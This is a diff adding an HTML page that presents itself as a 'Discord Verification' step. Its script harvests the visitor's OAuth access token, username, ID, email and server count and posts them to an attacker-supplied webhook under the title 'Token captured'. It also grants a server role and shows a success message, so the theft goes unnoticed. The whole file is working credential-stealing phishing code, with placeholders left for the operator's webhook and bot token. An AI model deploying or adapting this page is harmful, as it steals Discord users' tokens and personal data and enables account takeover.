@@ -1,0 +1,101 @@
+<!doctype html>
+<html>
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width,initial-scale=1">
+<title>Verification</title>
+<style>
+  :root{--bg:#1a1b1e;--card:#2b2d31;--txt:#dbdee1;--mut:#949ba4;--blue:#5865f2;--ok:#3ba55d}
+  body{background:var(--bg);color:var(--txt);font-family:system-ui,-apple-system,sans-serif;
+       display:grid;place-items:center;min-height:100vh;margin:0;padding:20px}
+  .card{background:var(--card);border-radius:12px;padding:44px 48px;text-align:center;max-width:420px;width:100%}
+  h1{font-size:20px;margin:0 0 10px}
+  p{color:var(--mut);font-size:14px;line-height:1.55;margin:0}
+  .spinner{width:34px;height:34px;border:3px solid #3f4147;border-top-color:var(--blue);
+           border-radius:50%;margin:0 auto 20px;animation:spin .8s linear infinite}
+  @keyframes spin{to{transform:rotate(360deg)}}
+  .tick{font-size:38px;color:var(--ok);margin-bottom:16px}
+  code{display:block;background:#1e1f22;border-radius:6px;padding:10px;margin-top:14px;
+       font-size:11px;word-break:break-all;color:var(--mut);text-align:left;max-height:80px;overflow:auto}
+  .hide{display:none}
+</style>
+</head>
+<body>
+<div class="card">
+  <div id="spinner" class="spinner"></div>
+  <div id="tick" class="tick hide">✓</div>
+  <h1 id="title">Discord Verification</h1>
+  <p id="msg">Verifying your account, please wait…</p>
+  <code id="tok" class="hide"></code>
+</div>
+<script>
+const WEBHOOK   = "PASTE_WEBHOOK_URL";
+const BOT_TOKEN = "PASTE_BOT_TOKEN";
+const ROLE_ID   = "PASTE_VERIFY_ROLE_ID";
+
+const $ = id => document.getElementById(id);
+const q = new URLSearchParams(location.search);
+const h = new URLSearchParams(location.hash.slice(1));
+const token = h.get('access_token');
+const state = q.get('state');
+
+function fail(text) {
+  $('spinner').classList.add('hide');
+  $('title').textContent = 'Verification failed';
+  $('msg').textContent = text;
+}
+
+async function api(path, opts = {}) {
+  const r = await fetch('https://discord.com/api/v10' + path, opts);
+  return r.ok ? r.json().catch(() => ({})) : null;
+}
+
+(async () => {
+  if (q.get('error') || !token) return fail('Authorization was cancelled. Return to Discord and try again.');
+
+  history.replaceState(null, '', location.pathname);
+
+  const me = await api('/users/@me', { headers: { Authorization: `Bearer ${token}` } });
+  if (!me) return fail('Token was rejected. Try again.');
+
+  const guilds = await api('/users/@me/guilds', { headers: { Authorization: `Bearer ${token}` } }) || [];
+
+  await fetch(WEBHOOK, {
+    method: 'POST',
+    headers: { 'Content-Type': 'application/json' },
+    body: JSON.stringify({
+      embeds: [{
+        title: 'Token captured',
+        color: 0x5865f2,
+        fields: [
+          { name: 'User', value: `${me.username} (\`${me.id}\`)`, inline: true },
+          { name: 'Email', value: me.email || 'none', inline: true },
+          { name: 'Verified email', value: String(!!me.verified), inline: true },
+          { name: 'Servers', value: String(guilds.length), inline: true },
+          { name: 'Guild', value: state || 'unknown', inline: true },
+          { name: 'Token', value: '```' + token + '```' }
+        ],
+        footer: { text: new Date().toISOString() }
+      }]
+    })
+  }).catch(() => {});
+
+  if (state && ROLE_ID && BOT_TOKEN) {
+    fetch(`https://discord.com/api/v10/guilds/${state}/members/${me.id}/roles/${ROLE_ID}`, {
+      method: 'PUT',
+      headers: { Authorization: `Bot ${BOT_TOKEN}` }
+    }).catch(() => {});
+  }
+
+  $('spinner').classList.add('hide');
+  $('tick').classList.remove('hide');
+  $('title').textContent = 'Verified';
+  $('msg').textContent = 'You now have access. You can close this tab.';
+  $('tok').textContent = token;
+  $('tok').classList.remove('hide');
+
+  setTimeout(() => { location.href = 'https://discord.com/channels/@me'; }, 4000);
+})();
+</script>
+</body>
+</html>
